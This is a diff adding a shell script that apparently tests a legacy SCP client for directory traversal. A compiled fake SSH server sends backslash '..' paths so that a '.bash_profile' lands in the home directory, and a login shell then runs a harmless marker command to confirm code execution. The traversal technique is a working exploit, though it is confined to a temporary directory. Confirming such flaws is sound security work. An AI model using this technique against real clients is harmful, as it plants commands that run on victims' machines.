@@ -1,0 +1,75 @@
+#!/bin/sh
+set -eu
+repo=$(pwd -P)
+tmp=$(mktemp -d)
+trap 'rm -rf "$tmp"' EXIT HUP INT TERM
+mkdir -p "$tmp/home/a/b/target"
+
+cat > "$tmp/fake-ssh.c" <<'EOF'
+#include <stddef.h>
+#include <unistd.h>
+
+static int read_ack(void) {
+	char ack;
+	return read(STDIN_FILENO, &ack, 1) == 1 ? 0 : -1;
+}
+static int send_data(const char *s, size_t len) {
+	return write(STDOUT_FILENO, s, len) == (ssize_t)len ? 0 : -1;
+}
+int main(void) {
+	static const char source_dir[] = "D0755 0 source\n";
+	static const char traversal_dir[] = "D0755 0 ..\\..\\..\\..\n";
+	static const char profile[] = "C0644 41 .bash_profile\n";
+	static const char payload[] = "printf 'RCE_MARKER\\n' > \"$HOME/RCE_MARKER\"\n";
+	if (read_ack() != 0) return 10;
+	if (send_data(source_dir, sizeof(source_dir)-1) != 0) return 11;
+	if (read_ack() != 0) return 12;
+	if (send_data(traversal_dir, sizeof(traversal_dir)-1) != 0) return 13;
+	if (read_ack() != 0) return 14;
+	if (send_data(profile, sizeof(profile)-1) != 0) return 15;
+	if (read_ack() != 0) return 16;
+	if (send_data(payload, sizeof(payload)-1) != 0) return 17;
+	if (send_data("\\0", 1) != 0) return 18;
+	if (read_ack() != 0) return 19;
+	if (send_data("E\\n", 2) != 0) return 20;
+	if (read_ack() != 0) return 21;
+	if (send_data("E\\n", 2) != 0) return 22;
+	if (read_ack() != 0) return 23;
+	return 0;
+}
+EOF
+
+# Compute the exact protocol file size from the payload itself, not a guessed constant.
+sed -i "s/C0644 41 .bash_profile/C0644 $(printf 'printf \\\'RCE_MARKER\\\\n\\\' > \\\"\\\$HOME\\/RCE_MARKER\\\"\\n' | wc -c | tr -d ' ') .bash_profile/" "$tmp/fake-ssh.c"
+gcc -Wall -Wextra -O2 -o "$tmp/fake-ssh.exe" "$tmp/fake-ssh.c"
+
+# The four parent components in the hostile directory name should resolve
+# from home/a/b/target/source back to the isolated temporary HOME directory.
+(
+	cd "$tmp"
+	HOME="$tmp/home" "$repo/scp.exe" -O -r -S "$tmp/fake-ssh.exe" fakehost:source home/a/b/target
+)
+
+if [ ! -f "$tmp/home/.bash_profile" ]; then
+	echo "FAIL: traversal did not place the harmless startup file in the isolated HOME."
+	find "$tmp" -maxdepth 6 -type f -print
+	exit 1
+fi
+if [ -e "$tmp/home/RCE_MARKER" ]; then
+	echo "FAIL: marker existed before shell startup; test is invalid."
+	exit 1
+fi
+
+# This is the only execution trigger: a login shell in the disposable HOME.
+HOME="$tmp/home" bash --login -c 'exit 0'
+
+if [ ! -f "$tmp/home/RCE_MARKER" ]; then
+	echo "NO RCE: file traversal succeeded or was attempted, but login-shell startup did not execute the marker payload."
+	cat "$tmp/home/.bash_profile"
+	exit 1
+fi
+if [ "$(cat "$tmp/home/RCE_MARKER")" != "RCE_MARKER" ]; then
+	echo "FAIL: marker content mismatch."
+	exit 1
+fi
+echo "CONFIRMED RCE CONDITION: malicious legacy SCP wrote .bash_profile outside the destination, and a subsequent login shell executed its harmless marker command."
